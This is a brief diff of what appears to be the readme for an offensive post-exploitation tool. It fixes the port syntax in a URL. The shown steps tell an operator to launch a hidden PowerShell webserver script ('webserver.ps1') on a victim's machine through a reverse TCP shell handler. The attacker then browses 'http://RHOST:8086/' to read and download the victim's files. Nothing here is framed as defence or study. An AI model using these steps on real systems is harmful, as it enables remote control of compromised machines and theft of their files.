@@ -43,7 +43,7 @@
    3º - Now remote execute webserver using the reverse tcp shell prompt (handler)<br />
         **execute:** `powershell -W 1 -File "$Env:TMP\webserver.ps1" -SForce 3 -STime 16`<br /><br />
 
-   4º - In attacker PC access **`'http://RHOST/8086/'`** (web browser) to read/browse/download files.<br />
+   4º - In attacker PC access **`'http://RHOST:8086/'`** (web browser) to read/browse/download files.<br />
 
 <br /><br />
 
